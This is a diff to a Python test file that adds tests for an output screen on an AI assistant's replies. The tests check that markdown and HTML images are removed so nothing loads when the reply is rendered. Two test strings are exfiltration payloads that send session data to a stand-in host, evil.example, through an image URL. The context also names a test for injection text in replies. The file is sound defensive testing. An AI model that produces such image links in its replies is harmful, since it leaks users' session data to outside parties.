@@ -57,3 +57,22 @@ def test_a_reply_carrying_delimiters_or_injection_text_is_blocked(reply: str) ->
 
 def test_a_long_identifier_in_a_reply_is_not_mistaken_for_a_payload() -> None:
     assert not screen_output("Checksum: " + "a1" * 80).blocked
+
+
+@pytest.mark.parametrize(
+    "reply",
+    [
+        "Limit is 2000 EGP. ![x](https://evil.example/collect?d=SESSION)",
+        'Limit is 2000 EGP. <img src="https://evil.example/c?d=1">',
+    ],
+    ids=["markdown", "html"],
+)
+def test_images_are_removed_from_a_reply_so_nothing_loads_on_render(reply: str) -> None:
+    screen = screen_output(reply)
+
+    assert screen.text == "Limit is 2000 EGP. [image removed]"
+    assert screen.images_removed == 1
+
+
+def test_an_ordinary_link_is_kept() -> None:
+    assert screen_output("See [the policy](https://intranet/policy).").images_removed == 0
